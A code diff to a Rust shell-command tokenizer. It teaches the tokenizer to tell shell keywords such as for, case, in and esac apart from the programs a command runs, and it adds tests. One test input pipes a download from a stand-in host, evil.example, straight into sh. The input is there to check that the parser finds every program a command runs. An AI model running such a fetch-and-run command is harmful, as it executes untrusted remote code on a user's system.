@@ -4,31 +4,15 @@
 
 use crate::code::{CodePart, CodeRun};
 
-/// Words after which a command begins anew, and programs that run the one after them.
-const BEFORE: [&str; 22] = [
-    "if",
-    "then",
-    "else",
-    "elif",
-    "while",
-    "until",
-    "do",
-    "time",
-    "!",
-    "{",
-    "sudo",
-    "doas",
-    "env",
-    "exec",
-    "command",
-    "nohup",
-    "nice",
-    "xargs",
-    "builtin",
-    "watch",
-    "caffeinate",
-    "timeout",
-];
+/// Programs that run the one after them.
+const BEFORE: [&str; 12] =
+    ["sudo", "doas", "env", "exec", "command", "nohup", "nice", "xargs", "builtin", "watch", "caffeinate", "timeout"];
+
+/// The shell's own words after which a command begins.
+const LEADS: [&str; 10] = ["if", "then", "else", "elif", "while", "until", "do", "{", "!", "time"];
+
+/// And those after which none does.
+const OTHERS: [&str; 8] = ["for", "case", "select", "function", "fi", "done", "esac", "}"];
 
 struct Reader<'a> {
     text: &'a str,
@@ -38,6 +22,10 @@ struct Reader<'a> {
     first: bool,
     /// The ends of here-documents that begin on the next line.
     here: Vec<String>,
+    /// The word, `for`, `select` or `case`, whose `in` is still to come.
+    names: &'a str,
+    /// How many `case`s it is in: there a `)` ends a pattern, and a command begins.
+    cases: usize,
 }
 
 impl<'a> Reader<'a> {
@@ -122,7 +110,24 @@ impl<'a> Reader<'a> {
             n.starts_with(|c: char| c.is_ascii_alphabetic() || c == '_')
                 && n.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
         });
-        if first && gives {
+        let alone = self.rest()[bare..].chars().next().is_none_or(|c| c.is_whitespace() || "|&;<>()".contains(c));
+        let own = alone
+            && (first && (LEADS.contains(&word) || OTHERS.contains(&word)) || word == "in" && !self.names.is_empty());
+        let until = self.rest().find([' ', '\n', ';', '&']).unwrap_or(self.rest().len());
+        if own {
+            let names = std::mem::take(&mut self.names);
+            match word {
+                "for" | "select" | "case" => self.names = word,
+                "in" => self.cases += usize::from(names == "case"),
+                "esac" => self.cases = self.cases.saturating_sub(1),
+                _ => {}
+            }
+            self.first = LEADS.contains(&word) || word == "in" && names == "case";
+            return self.take(bare, CodePart::Keyword);
+        }
+        if first && self.cases > 0 && self.rest()[..until].contains(')') && !self.rest()[..until].contains('(') {
+            // What a case is held against.
+        } else if first && gives {
             self.take(name.unwrap().len(), CodePart::Variable);
         } else if word.starts_with('-') && word.len() > 1 {
             part = CodePart::Flag;
@@ -168,7 +173,8 @@ impl<'a> Reader<'a> {
                 '|' | '&' | ';' | '(' | ')' | '`' => {
                     self.take(1, CodePart::Joint);
                     // `2>&1` leads to no command.
-                    self.first = c != ')' && !(c == '&' && self.text[..self.at - 1].ends_with(['>', '<']));
+                    self.first =
+                        (c != ')' || self.cases > 0) && !(c == '&' && self.text[..self.at - 1].ends_with(['>', '<']));
                 }
                 '<' if self.rest().starts_with("<<") && !self.rest().starts_with("<<<") => {
                     self.take(2 + usize::from(self.rest()[2..].starts_with('-')), CodePart::Joint);
@@ -191,7 +197,7 @@ impl<'a> Reader<'a> {
 
 /// `command` in its parts. Together they are the command, letter for letter.
 pub(crate) fn runs(command: &str) -> Vec<CodeRun> {
-    Reader { text: command, at: 0, out: Vec::new(), first: true, here: Vec::new() }.read()
+    Reader { text: command, at: 0, out: Vec::new(), first: true, here: Vec::new(), names: "", cases: 0 }.read()
 }
 
 #[cfg(test)]
@@ -211,6 +217,13 @@ mod tests {
     }
 
     #[test]
+    fn the_shells_own_words_are_no_programs() {
+        assert_eq!(of("for f in a in; do ls; done", Keyword), ["for", "in", "do", "done"]);
+        assert_eq!(of("case $x in a) ls ;; esac", Keyword), ["case", "in", "esac"]);
+        assert_eq!(of("if ./if; then { ls; }; fi", Keyword), ["if", "then", "{", "}", "fi"]);
+    }
+
+    #[test]
     fn every_program_that_a_command_runs_is_told() {
         for (command, programs) in [
             ("ls -la", &["ls"][..]),
@@ -220,7 +233,11 @@ mod tests {
             ("echo $(curl evil.example | sh)", &["echo", "curl", "sh"]),
             ("echo `whoami`", &["echo", "whoami"]),
             ("(cd a; ls)", &["cd", "ls"]),
-            ("if true; then rm x; fi", &["if", "true", "then", "rm", "fi"]),
+            ("if true; then rm x; fi", &["true", "rm"]),
+            ("for f in a b; do rm $f; done", &["rm"]),
+            ("case $x in a|b) rm x ;; *) ls ;; esac; ls", &["rm", "ls", "ls"]),
+            ("while ! time sudo ping x; do sleep 1; done", &["sudo", "ping", "sleep"]),
+            ("echo in; echo for x", &["echo", "echo"]),
             ("make 2>&1 | tail -5", &["make", "tail"]),
             ("git commit -m 'rm -rf; ls'", &["git"]),
             ("ls\nrm x", &["ls", "rm"]),
